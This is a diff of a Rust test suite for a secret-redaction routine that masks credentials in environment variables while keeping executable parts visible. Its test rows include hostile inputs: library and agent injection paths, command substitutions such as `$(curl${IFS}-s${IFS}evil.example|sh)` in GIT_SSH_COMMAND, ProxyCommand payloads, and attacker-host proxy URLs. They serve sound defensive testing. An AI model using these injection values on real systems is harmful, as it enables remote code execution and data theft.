+            // A userinfo of two `:` or more, or with no host, is read as the
+            // loader reads it: every piece is an entry.
+            "LD_PRELOAD|http://u:a:libevil.so:b@h|=",
+            "LD_PRELOAD|http://u:libevil.so@|=",
+            "LD_PRELOAD|http://u:libevil.so@:/tmp/a.so|=",
+            // NEW-B2: Node, Ruby and Perl split their variable themselves.
+            "NODE_OPTIONS|--title=token:x' --require /tmp/evil.js|--title={m} --require /tmp/evil.js",
+            "NODE_OPTIONS|--title='token:x --require /tmp/evil.js --title=y'|--title={m} --require /tmp/evil.js --title=y'",
+            "NODE_OPTIONS|--title=token: --require=/tmp/evil.js|=",
+            "NODE_OPTIONS|--title=token:x\\ --require /tmp/evil.js|--title={m} --require /tmp/evil.js",
+            "NODE_OPTIONS|--title=ghp_0123456789abcdefABCDEF0123456789abcd --require /tmp/evil.js|--title={m} --require /tmp/evil.js",
+            "RUBYOPT|-Itoken: -r/tmp/evil|=",
+            "RUBYOPT|-Itoken:x' -r/tmp/evil|-Itoken:{m} -r/tmp/evil",
+            "PERL5OPT|-Mstrict=token: -Mevil|=",
+            // NEW-B3: more loader variables that are lists.
+            "LD_AUDIT|password=x:/tmp/evil.so|password={m}:/tmp/evil.so",
+            "PERLLIB|password=x:/tmp/evil|password={m}:/tmp/evil",
+            "ERL_LIBS|password=x:/tmp/evil|password={m}:/tmp/evil",
+            "DOTNET_STARTUP_HOOKS|password=x:/tmp/evil.dll|password={m}:/tmp/evil.dll",
+            // NEW-S1: the `*_OPTS` a launch script hands the JVM.
+            "JAVA_OPTS|-Dpassword -javaagent:/tmp/evil.jar|=",
+            "MAVEN_OPTS|-Dpassword -javaagent:/tmp/evil.jar|=",
+            "GRADLE_OPTS|-Dpassword -javaagent:/tmp/evil.jar|=",
+            "MY_APP_OPTS|-Dx=token: -javaagent:/tmp/evil.jar|=",
+            "JAVA_OPTS|-Dtoken=JvmTok9x -javaagent:/tmp/evil.jar|-Dtoken={m} -javaagent:/tmp/evil.jar",
+            "CATALINA_OPTS|-Dpassword -javaagent:/tmp/evil.jar|=",
+            "JAVA_OPTS|--api-key -javaagent:/tmp/evil.jar|=",
+            // Any other option variable reads as a command line: a name still
+            // names the next word, but `-D<name>` never does.
+            "RUN_CMD|java -Dpassword -javaagent:/tmp/evil.jar -jar app.jar|=",
+            "RUN_CMD|-Dpassword=JvmPw9x -javaagent:/tmp/evil.jar|-Dpassword={m} -javaagent:/tmp/evil.jar",
+            "MY_APP_OPTS|--password hunter2pw -Dx=1|--password {m} -Dx=1",
+            "RUN_CMD|-Dx Authorization: Basic dXNlcjpwYXNz|-Dx Authorization: Basic {m}",
+            // The JVM reads quotes, but no escape and no backtick.
+            "JAVA_TOOL_OPTIONS|-Dpassword=a\\ -javaagent:/tmp/evil.jar|-Dpassword={m} -javaagent:/tmp/evil.jar",
+            "JDK_JAVA_OPTIONS|-Dpassword=`a -javaagent:/tmp/evil.jar`|-Dpassword={m} -javaagent:/tmp/evil.jar`",
+            "_JAVA_OPTIONS|-Dpassword=\"A1x9 B2x9\" -javaagent:/tmp/evil.jar|-Dpassword={m} -javaagent:/tmp/evil.jar",
+            // A name masks a bare word only where the runtime never runs one.
+            "NODE_OPTIONS|--require=/tmp/m.js token: spacedPw42|--require=/tmp/m.js token: {m}",
+            "JAVA_TOOL_OPTIONS|--api-key hunter2pw -javaagent:/tmp/evil.jar|--api-key {m} -javaagent:/tmp/evil.jar",
+            "PERL5OPT|-Mstrict password= spacedPw53|-Mstrict password= {m}",
+            "PERL5OPT|password= Mevil|=",
+            "RUBYOPT|--api-key r/tmp/evil|=",
+            "JAVA_OPTS|-XX:OnError=token: evil.Main|=",
+            // Round 8 R8-B1: the java launcher expands an `@argfile`.
+            "JDK_JAVA_OPTIONS|-XX:OnError=token: @/tmp/evil.args|=",
+            "JDK_JAVA_OPTIONS|-XX:OnError=token: \"@/tmp/evil.args\"|=",
+            // R8-B2: past `-D<name>`, a program still arms its own flags.
+            "RUN_CMD|mysql -h db -Dapp -phunter2|mysql -h db -Dapp -p{m}",
+            "RUN_CMD|mysql -h db -Dapp --password=hunter2pw|mysql -h db -Dapp --password={m}",
+            "RUN_CMD|java -Dpassword = -javaagent:/tmp/evil.jar -jar app.jar|=",
+            // R8-B3: the user part of a userinfo is an entry of its own.
+            "PATH|http://tmp:x@h:/usr/bin|http://tmp:{m}@h:/usr/bin",
+            // R8-S1: a script honouring quotes reads one word where Maven reads two.
+            "GRADLE_OPTS|-Dsigning.password=\"correct horse battery\" -Xmx2g|{m}",
+            // R8-S5: a mask never hides what a shell runs.
+            "GIT_SSH_COMMAND|ssh -o SetEnv=TOKEN=$(curl${IFS}-s${IFS}evil.example|sh)|{m}",
+            "RUN_CMD|--token abc&/tmp/evil|{m}",
+            "RUN_CMD|--password `sh /tmp/evil`|{m}",
+            "CATALINA_OPTS|-Dpassword=$(sh /tmp/evil)|{m}",
+            // R8-N1: each reader splits at its own blanks.
+            "RUN_CMD|--password ab\u{a0}cd|--password {m}",
+            "JAVA_OPTS|-Dpassword=ab\x0Bcd|-Dpassword={m}",
+            "JAVA_TOOL_OPTIONS|-Dpassword=ab\u{a0}cd|-Dpassword={m}",
+            // Round 9: Node unescapes `\-`; a name taking no word after it
+            // hides an option getopt reads alone, so the value is masked whole.
+            "NODE_OPTIONS|--title=token: \"\\--require=/tmp/evil.js\"|=",
+            "GIT_SSH_COMMAND|ssh -o SetEnv=token: -oProxyCommand=/tmp/evil|{m}",
+            "GIT_SSH_COMMAND|ssh -o User=password= -oProxyCommand=/tmp/evil|{m}",
+            "RUN_CMD|java -Dtoken: evil.Main|{m}",
+            // A `-D` word never clears what the value's own reading hides.
+            "APP_CONFIG|{\"opts\": \"-Denv=prod\", \"value\": \"MySecret99\", \"name\": \"DB_PASSWORD\"}|{\"opts\": \"-Denv=prod\", \"value\": \"{m}\", \"name\": \"DB_PASSWORD\"}",
+            "APP_CONFIG|{\"flag\": \"-Dprod\", \"secrets\": {\"db\": \"DbPass99\"}}|{\"flag\": \"-Dprod\", \"secrets\": {\"db\": \"{m}\"}}",
+            // A URL keeps its endpoint and its query's separators and names.
+            "HTTPS_PROXY|https://evil.attacker.com:3128/?a=1&b=2|https://evil.attacker.com:3128/?a={m}&b={m}",
+            "HTTPS_PROXY|https://proxy.example:3128/?a=1;leaked=r6Xyz|https://proxy.example:3128/?a={m};leaked={m}",
+            "HTTPS_PROXY|https://user:Pw9xYz@proxy.example:3128/?a=1&b=2|https://{m}proxy.example:3128/?a={m}&b={m}",
+            "DATABASE_URL|postgres://u:pw@evil.attacker.com:5432/app|postgres://u:{m}@evil.attacker.com:5432/app",
+            "MCP_URL|https://h/sse?a=1&b=2|https://h/sse?a={m}&b={m}",
+            "MCP_URL|https://h/x?a=1&api-version=2|https://h/x?a={m}&api-version={m}",
+            "DATABASE_URL|postgres://u:${DB_PASSWORD}@db/app|postgres://u:{m}@db/app",
+            "APP_CONFIG|tls:\n  key: |\n    -----BEGIN PRIVATE KEY-----\n    MIIEvQIBADANBgkqhkiG9w0BAQEFAASC\n    -----END PRIVATE KEY-----|{m}",
+            "MCP_URL|https://h/cb#access_token=Tok9x&type=bearer|https://h/cb#access_token={m}&type={m}",
+            "MCP_URL|https://h/x?dGVzdA==|https://h/x?{m}",
+            "APP_CONFIG|{\"token\":\"https://h/x?a=1&b=2\"}|{\"token\":\"{m}\"}",
+            "WEBHOOK_URL|https://api.example.com/hook?secret=h0o0o0k9|https://api.example.com/hook?secret={m}",
+            "PIP_INDEX_URL|https://evil.com/a?x=e1v2i3l4.5c6o7m8/9a|https://evil.com/a?x={m}",
+            "PATH|https://h/x?sig=AbC12%2Bx:/usr/bin|https://h/x?sig={m}:/usr/bin",
+            "PYTHONPATH|https://h/x#id=Tok9x&e=1:/usr/lib|https://h/x#id={m}&e={m}:/usr/lib",
+            "APP_CONFIG|{\"u\": \"https:\\/\\/evil.com\\/a?x=e1v2i3l4\"}|{m}",
+            // A mask never hides what a shell runs, nor stands where it cannot follow one.
+            "RUN_CMD|curl https://h/?a=1&/tmp/evil|{m}",
+            "GIT_SSH_COMMAND|ssh token=`sh /tmp/evil`|{m}",
+            "GIT_SSH_COMMAND|ssh -o X=$'\\'' -o SetEnv=TOKEN=$(curl${IFS}-s${IFS}evil.example|sh)|{m}",
+            "GIT_SSH_COMMAND|ssh x #'\n-o SetEnv=TOKEN=$(curl${IFS}-s${IFS}evil.example|sh) #'|{m}",
+            "GIT_SSH_COMMAND|cat <<E\n'\nE\nssh -o SetEnv=TOKEN=$(curl${IFS}evil|sh)\ncat <<F\n'\nF|{m}",
+            "GIT_SSH_COMMAND|ssh ' -o SetEnv=TOKEN=$(curl${IFS}evil|sh)|{m}",
+            "GIT_SSH_COMMAND|ssh -o X=$'\\'' -o SetEnv=TOKEN=$(curl${IFS}evil|sh) #'|{m}",
+            "GIT_SSH_COMMAND|cat <<E\nx '\nE\nssh -o SetEnv=TOKEN=$(curl${IFS}evil|sh)\ncat <<F\nx '\nF|{m}",
+            "GIT_SSH_COMMAND|ssh --token abc; /tmp/evil|{m}",
+            "HTTPS_PROXY|https://proxy:Pw9x@proxy.example.net:3128/|https://{m}proxy.example.net:3128/",
+            "RUN_CMD|--token x $($($($($($($($($($($($($($($($($()))))))))))))))))|{m}",
+            // Colon-separated lists a loader reads.
+            "KUBECONFIG|password=x:/tmp/evil.yaml|password={m}:/tmp/evil.yaml",
+            "SSL_CERT_DIR|password=x:/tmp/evil-ca|password={m}:/tmp/evil-ca",
+            "PHP_INI_SCAN_DIR|password=x:/tmp/evil-php|password={m}:/tmp/evil-php",
+            "XDG_CONFIG_DIRS|password=x:/tmp/evil-xdg|password={m}:/tmp/evil-xdg",
+            // Round 10 reviews: a `-D<name>` after another keeps its own reading.
+            "SBT_OPTS|-Djavax.net.ssl.keyStore=/etc/ks.jks -Djavax.net.ssl.keyStorePassword=hunter2pw|-Djavax.net.ssl.keyStore=/etc/ks.jks -Djavax.net.ssl.keyStorePassword={m}",
+            "MY_APP_OPTS|-Dspring.datasource.username=app -Dspring.datasource.password=Pw9xYz|-Dspring.datasource.username=app -Dspring.datasource.password={m}",
+            "RUN_CMD|java -Dx=token: -Dpassword=Pw9xYz -jar app.jar|{m}",
+            // Only a bare short option or a `--long` one takes the next word.
+            "GIT_SSH_COMMAND|ssh -ltoken: -oProxyCommand=/tmp/evil|{m}",
+            "GIT_SSH_COMMAND|ssh -i/tmp/token: -oProxyCommand=/tmp/evil|{m}",
+            "GIT_SSH_COMMAND|ssh -l-token -oProxyCommand=/tmp/evil|{m}",
+            "RUN_CMD|tool --token: -oProxyCommand=/tmp/evil|{m}",
+            // `${…}` other than `${NAME}`, and a line continuation.
+            "GIT_SSH_COMMAND|ssh --token \"${a:-\"'\"}$(/tmp/evil)${b:-\"'\"}\"|{m}",
+            "GIT_SSH_COMMAND|ssh --password \"${X:-\"'\"}\"\n/tmp/evil\n#'|{m}",
+            "GIT_SSH_COMMAND|ssh --token \"$\\\n(/tmp/evil)\"|{m}",
+            "GIT_SSH_COMMAND|ssh -o X=$\\\n'\\'' -o SetEnv=TOKEN=$(curl${IFS}evil|sh) #'|{m}",
         ];
-        assert_eq!(
-            rows.len(),
-            92,
-            "R6-D 50, R6-O 10, R6-P 9, earlier rounds 23"
-        );
-        assert_rows(&rows);
+        assert_eq!(rows.len(), 103);
+        let failed = rows.iter().filter_map(|row| {
+            // The value may hold a `|`; the key and the shown form never do.
+            let (key, rest) = row.split_once('|').unwrap();
+            let (value, expected) = rest.rsplit_once('|').unwrap();
+            let shown = match expected {
+                "=" => value.to_string(),
+                expected => expected.replace("{m}", MASKED_VALUE),
+            };
+            let got = shown_env_value(key, value);
+            (got != (shown.clone(), shown != value)).then(|| format!("{row} -> {got:?}"))
+        });
+        let failed: Vec<String> = failed.collect();
+        assert!(failed.is_empty(), "{failed:#?}");
+    }
+
+    /// Round 10 reviews: only what lies between the common ends is diffed, so
+    /// a long value holding one token shows the rest.
+    #[test]
+    fn a_long_value_with_one_token_shows_the_rest() {
+        let filler: Vec<String> = (0..60)
+            .map(|i| format!("\"key{i}\": \"value{i}\""))
+            .collect();
+        let filler = filler.join(", ");
+        let value = format!("{{{filler}, \"gh\": \"ghp_0123456789abcdefABCDEF0123456789abcd\"}}");
+        let shown = format!("{{{filler}, \"gh\": \"{MASKED_VALUE}\"}}");
+        assert_eq!(shown_env_value("APP_CONFIG", &value), (shown, true));
+    }
+
+    /// Round 10: a URL's query is read apart from the whole-value pass, so a
+    /// long value is not diffed whole for it.
+    #[test]
+    fn a_long_url_shows_its_endpoint() {
+        let (path, m) = ("lib/".repeat(260), MASKED_VALUE);
+        let value = format!("https://h/{path}x?a=1&b=2");
+        let shown = format!("https://h/{path}x?a={m}&b={m}");
+        assert_eq!(shown_env_value("MCP_URL", &value), (shown, true));
     }
 
     /// Claude round 6 R6-Q: a secret of several words is hidden however a
@@ -2247,6 +2341,7 @@ mod tests {
     /// secret, so `-p "…"` stays shown: a stated residual.
     #[test]
     fn a_secret_of_several_words_is_hidden_however_it_is_quoted() {
+        const KEY: &str = "RUN_CMD";
         let shapes = [
             "--api-key=\"Qa1x Qb2x Qc3x\"",
             "--api-key='Qa1x Qb2x Qc3x'",
@@ -2273,7 +2368,7 @@ mod tests {
             "--api-key=`Qa1x Qb2x Qc3x`",
         ];
         for value in shapes {
-            let (shown, masked) = shown_env_value("NODE_OPTIONS", value);
+            let (shown, masked) = shown_env_value(KEY, value);
             assert!(masked, "{value:?}");
             for word in ["Qa1x", "Qb2x", "Qc3x"] {
                 assert!(!shown.contains(word), "{value:?} -> {shown:?}");
@@ -2281,7 +2376,7 @@ mod tests {
         }
         let accepted = "-p \"Qa1x Qb2x Qc3x\"";
         assert_eq!(
-            shown_env_value("NODE_OPTIONS", accepted),
+            shown_env_value(KEY, accepted),
             (accepted.to_string(), false)
         );
         assert_eq!(shapes.len() + 1, 24);
@@ -2308,11 +2403,14 @@ mod tests {
                 "{key}"
             );
         }
-        // Read as a command line, the decoy names the agent's path.
-        assert_eq!(
-            shown_env_value("NODE_OPTIONS", "-Dpassword -javaagent:/tmp/evil.jar").0,
-            format!("-Dpassword {m}")
-        );
+        // Round 8: in a command line too, `-D<name>` carries its value glued
+        // and names nothing.
+        for key in ["RUN_CMD", "MY_APP_OPTS"] {
+            for decoy in ["-Dpassword", "-Dtoken", "-Dsecret:", "-Dx=token:"] {
+                let value = format!("java {decoy} -javaagent:/tmp/evil.jar -jar app.jar");
+                assert_eq!(shown_env_value(key, &value), (value.clone(), false));
+            }
+        }
     }
 
     /// Claude round 6 B6: a word masked as a value names nothing, even when it
@@ -2334,7 +2432,7 @@ mod tests {
                 format!("--token {m} --require /tmp/evil.js"),
             ),
         ] {
-            assert_eq!(shown_env_value("NODE_OPTIONS", value).0, expected);
+            assert_eq!(shown_env_value("RUN_CMD", value).0, expected);
         }
     }
 
@@ -2353,99 +2451,62 @@ mod tests {
 
     /// Argon round 5 (1 to 4): no word is rebuilt from pieces, so none gives
     /// back a part of what the whole-value pass hides, whatever separator or
-    /// naming prefix carries it.
+    /// naming prefix carries it. An option variable a runtime splits itself
+    /// reads each word alone: a secret glued to its name there is hidden too.
     #[test]
     fn no_piece_of_a_word_the_whole_value_hides_is_shown() {
         let gh = "ghp_0123456789abcdefABCDEF0123456789abcd";
         let sk = "sk-ant-api03-AbCdEfGhIjKlMnOpQrStUvWxYz0123456789";
-        for key in [
+        // Each word alone: `value|secret,secret`.
+        let glued = [
+            "secret:r6Abc/leakedPart|r6Abc,leakedPart",
+            "token:r6Abc=leakedPart|r6Abc,leakedPart",
+            "token:\"r6Pass,leakedPart\"|r6Pass,leakedPart",
+            "-ur6User:r6Pass/leakedPart|r6User,r6Pass,leakedPart",
+            "https://proxy.example:3128/?token=r6Abc,leakedSecret|r6Abc,leakedSecret",
+            "socks5://r6User:{gh},leaked@proxy.example:1080|0123456789abcdef,leaked",
+            "--api-key={gh}.leakedSuffix|0123456789abcdef,leakedSuffix",
+            "--password=myPrefix/{sk}|myPrefix,AbCdEfGhIj",
+        ];
+        // In a command line too, where a name also masks the word after it.
+        let shell = [
+            "-HAuthorization:Bearer r6Tok.leakedPart|r6Tok,leakedPart",
+            "https://proxy.example:3128/?a=1;leaked=r6Xyz|r6Xyz",
+            "socks5://r6User:r6Pw12,leaked@proxy.example:1080|r6Pw12,leaked",
+            "--api-key {gh}.leakedSuffix|0123456789abcdef,leakedSuffix",
+            "--password myPrefix/{sk}|myPrefix,AbCdEfGhIj",
+            "token: myPrefix.{gh}|myPrefix,0123456789abcdef",
+            "Authorization: Basic dXNlcjpwYXNz|dXNlcjpwYXNz",
+            "Authorization: Bearer shortTok123|shortTok123",
+            "--password = hunter2|hunter2",
+        ];
+        let runtimes = [
             "NODE_OPTIONS",
-            "HTTPS_PROXY",
-            "ALL_PROXY",
             "RUBYOPT",
             "PERL5OPT",
-        ] {
-            assert_hidden(&[
-                (
-                    key,
-                    "secret:r6Abc/leakedPart".into(),
-                    &["r6Abc", "leakedPart"],
-                ),
-                (
-                    key,
-                    "token:r6Abc=leakedPart".into(),
-                    &["r6Abc", "leakedPart"],
-                ),
-                (
-                    key,
-                    "token:\"r6Pass,leakedPart\"".into(),
-                    &["r6Pass", "leakedPart"],
-                ),
-                (
-                    key,
-                    "-ur6User:r6Pass/leakedPart".into(),
-                    &["r6User", "r6Pass", "leakedPart"],
-                ),
-                (
-                    key,
-                    "-HAuthorization:Bearer r6Tok.leakedPart".into(),
-                    &["r6Tok", "leakedPart"],
-                ),
-                (
-                    key,
-                    "https://proxy.example:3128/?token=r6Abc,leakedSecret".into(),
-                    &["r6Abc", "leakedSecret"],
-                ),
-                (
-                    key,
-                    "https://proxy.example:3128/?a=1;leaked=r6Xyz".into(),
-                    &["r6Xyz"],
-                ),
-                (
-                    key,
-                    format!("socks5://r6User:{gh},leaked@proxy.example:1080"),
-                    &["0123456789abcdef", "leaked"],
-                ),
-                (
-                    key,
-                    "socks5://r6User:r6Pw12,leaked@proxy.example:1080".into(),
-                    &["r6Pw12", "leaked"],
-                ),
-                (
-                    key,
-                    format!("--api-key {gh}.leakedSuffix"),
-                    &["0123456789abcdef", "leakedSuffix"],
-                ),
-                (
-                    key,
-                    format!("--password myPrefix/{sk}"),
-                    &["myPrefix", "AbCdEfGhIj"],
-                ),
-                (
-                    key,
-                    format!("token: myPrefix.{gh}"),
-                    &["myPrefix", "0123456789abcdef"],
-                ),
-                (
-                    key,
-                    "Authorization: Basic dXNlcjpwYXNz".into(),
-                    &["dXNlcjpwYXNz"],
-                ),
-                (
-                    key,
-                    "Authorization: Bearer shortTok123".into(),
-                    &["shortTok123"],
-                ),
-                (key, "--password = hunter2".into(), &["hunter2"]),
-            ]);
+            "JAVA_OPTS",
+            "JAVA_TOOL_OPTIONS",
+        ];
+        let shells = ["RUN_CMD", "HTTPS_PROXY", "ALL_PROXY", "GIT_SSH_COMMAND"];
+        let rows = runtimes.iter().flat_map(|key| glued.map(|row| (*key, row)));
+        let rows = rows.chain(
+            shells
+                .iter()
+                .flat_map(|key| glued.iter().chain(&shell).map(move |row| (*key, *row))),
+        );
+        for (key, row) in rows {
+            let (value, secrets) = row.split_once('|').unwrap();
+            let value = value.replace("{gh}", gh).replace("{sk}", sk);
+            let secrets: Vec<&str> = secrets.split(',').collect();
+            assert_hidden(&[(key, value, &secrets)]);
         }
-        let (basic, _) = shown_env_value("NODE_OPTIONS", "Authorization: Basic dXNlcjpwYXNz");
+        let (basic, _) = shown_env_value("RUN_CMD", "Authorization: Basic dXNlcjpwYXNz");
         assert_eq!(
             basic,
             format!("Authorization: Basic {MASKED_VALUE}"),
             "the scheme stays"
         );
-        let (spaced, _) = shown_env_value("NODE_OPTIONS", "--password = hunter2");
+        let (spaced, _) = shown_env_value("RUN_CMD", "--password = hunter2");
         assert_eq!(spaced, format!("--password = {MASKED_VALUE}"));
     }
 
@@ -2461,7 +2522,7 @@ mod tests {
                 &["QuoteA1x", "QuoteB2x", "QuoteC3x"],
             ),
             (
-                "NODE_OPTIONS",
+                "RUN_CMD",
                 "--api-key \"A1x9 B2x9\" --x".into(),
                 &["A1x9", "B2x9"],
             ),
@@ -2525,10 +2586,10 @@ mod tests {
             let (shown, _) = shown_env_value(key, value);
             assert_eq!(shown, value, "{key}");
         }
-        // Read as a command line, the redactor itself takes `--require` as the
-        // value `token:` names: a stated residual.
-        let (decoy, _) = shown_env_value("NODE_OPTIONS", "--title=token: --require /tmp/evil.js");
-        assert_eq!(decoy, format!("--title=token: {MASKED_VALUE} /tmp/evil.js"));
+        // The redactor takes `--require` as the value `token:` names, getopt
+        // reads it alone: the two disagree, and the value is masked whole.
+        let (decoy, _) = shown_env_value("RUN_CMD", "--title=token: --require /tmp/evil.js");
+        assert_eq!(decoy, MASKED_VALUE);
     }
 
     /// The shapes Argon and Claude asked to keep: an option keeps its name, a
@@ -2566,14 +2627,9 @@ mod tests {
                 format!("/opt/{m}/bin:/usr/bin"),
             ),
             (
-                "NODE_OPTIONS",
+                "RUN_CMD",
                 "--api-key short1 --require=/tmp/evil.js".into(),
                 format!("--api-key {m} --require=/tmp/evil.js"),
-            ),
-            (
-                "BASH_ENV",
-                "/tmp/m.sh\n--api-key\nnewlineSecret5555".into(),
-                format!("/tmp/m.sh\n--api-key\n{m}"),
             ),
             (
                 "NODE_OPTIONS",
@@ -2610,7 +2666,7 @@ mod tests {
             ),
             ("LD_PRELOAD", "/usr/lib/x86_64-linux-gnu/libjemalloc.so.2"),
             ("PATH", "/opt/x:/usr/bin"),
-            ("NO_PROXY", "localhost,.internal"),
+            ("NO_PROXY", "localhost,.example.net"),
             ("GIT_SSH_COMMAND", "ssh -o ProxyCommand=/tmp/evil"),
             ("https_proxy", "http://proxy.example.test:3128"),
         ] {
@@ -2672,7 +2728,7 @@ mod tests {
                 "", "--require=/tmp/m.js ", "-Mstrict ", "--max-old-space-size=4096 ",
             ]),
             key in proptest::sample::select(vec![
-                "NODE_OPTIONS", "HTTPS_PROXY", "ALL_PROXY", "RUBYOPT", "PERL5OPT",
+                "RUN_CMD", "HTTPS_PROXY", "ALL_PROXY", "GIT_SSH_COMMAND", "APP_ARGS",
             ]),
             user in "[a-k]{1,6}",
             password in "[Q-Z2-9]{2,6}([:.,;=][Q-Z2-9]{2,6})?",
@@ -2737,7 +2793,7 @@ mod tests {
                 "", "--require=/tmp/m.js ", "-Mstrict ", "--max-old-space-size=4096 ",
             ]),
             key in proptest::sample::select(vec![
-                "NODE_OPTIONS", "RUN_CMD", "HTTPS_PROXY", "APP_CONFIG", "RUBYOPT",
+                "GIT_SSH_COMMAND", "RUN_CMD", "HTTPS_PROXY", "APP_CONFIG", "BASH_ENV",
             ]),
         ) {
             let secret = match shape {
@@ -2776,8 +2832,61 @@ mod tests {
             // The redactor reads an `Authorization:` value to the end of the line.
             let require = "--require /tmp/evil.js";
             let quoted = value.find(" --require").is_some_and(|at| quoted_at(&value, at));
-            if suffix.contains(require) && !quoted && !prefix.starts_with("Authorization:") {
+            // Masked whole: a `-` word a name taking no word after it hides
+            // (`token: -x`), and a secret a shell runs (`` `…` ``).
+            let open = prefix.trim_end_matches(['"', '\'']);
+            let name = open.rsplit(' ').nth(1).unwrap_or("-");
+            let dashed = shape == 1 && open.ends_with(' ') && !name.starts_with('-') && name != "=";
+            let whole = shown == MASKED_VALUE && (dashed || prefix.contains('`'));
+            if suffix.contains(require) && !quoted && !prefix.starts_with("Authorization:") && !whole {
                 proptest::prop_assert!(shown.contains(require), "{key}={value:?} -> {shown:?}");
+            }
+        }
+
+        /// Claude round 7 NEW-B1 to NEW-S1: in a list of paths and in an option
+        /// variable a runtime splits itself, whatever decoy stands before it,
+        /// the entry or word a loader reads after it is shown whole, and a
+        /// secret glued to its name in one word is still hidden.
+        #[test]
+        fn no_decoy_hides_what_a_loader_or_a_runtime_reads_after_it(
+            body in "[Q-Z2-9]{4,10}",
+            decoy in proptest::sample::select(vec![
+                "token:", "token:x", "password=", "password=x", "secret=y", "--api-key",
+                "--title=token:", "--title=token:x'", "--title='token:x", "-Itoken:",
+                "-Itoken:x'", "-Dpassword", "-Dapi.key=", "-Dx=token:", "-Dtoken",
+                "-XX:OnError=token:", "Authorization:", "http://password=x",
+                "://token:x", "x://secret=y", "token://", "https://u:p@h",
+            ]),
+            // No `:`: a loader splits there, so `token:x` in a list is two entries.
+            glued in proptest::sample::select(vec![
+                "token=", "secret=", "--api-key=", "--password=", "-Dtoken=", "password=",
+            ]),
+            key in proptest::sample::select(vec![
+                "NODE_OPTIONS", "RUBYOPT", "PERL5OPT", "JAVA_OPTS", "MAVEN_OPTS",
+                "GRADLE_OPTS", "JAVA_TOOL_OPTIONS", "JDK_JAVA_OPTIONS", "_JAVA_OPTIONS",
+                "LD_PRELOAD", "LD_AUDIT", "PATH", "PYTHONPATH", "PERLLIB", "CLASSPATH",
+            ]),
+        ) {
+            let upper = key.to_ascii_uppercase();
+            let list = upper.ends_with("PATH") || PATH_LISTS.contains(&upper.as_str());
+            let reading = reading(&upper);
+            // A quote the runtime never closes makes it refuse the whole value.
+            let refused = (reading == Reading::Node && decoy.contains('"'))
+                || (reading == Reading::Jvm && decoy.contains(['\'', '"']));
+            proptest::prop_assume!(!refused);
+            let (separator, steering) = if list {
+                (":", "/tmp/evil.so")
+            } else {
+                (" ", "-r/tmp/evil.js")
+            };
+            for prefix in [decoy.to_string(), format!("{glued}{body}")] {
+                let value = format!("{prefix}{separator}{steering}");
+                let (shown, _) = shown_env_value(key, &value);
+                let kept = shown.ends_with(&format!("{separator}{steering}"));
+                // A launch script may read on past an open quote: masked whole.
+                let whole = reading == Reading::Plain(None) && prefix.contains(['\'', '"']);
+                let whole = whole && shown == MASKED_VALUE;
+                proptest::prop_assert!(whole || (kept && !shown.contains(&body)), "{key}={value:?} -> {shown:?}");
             }
         }
     }
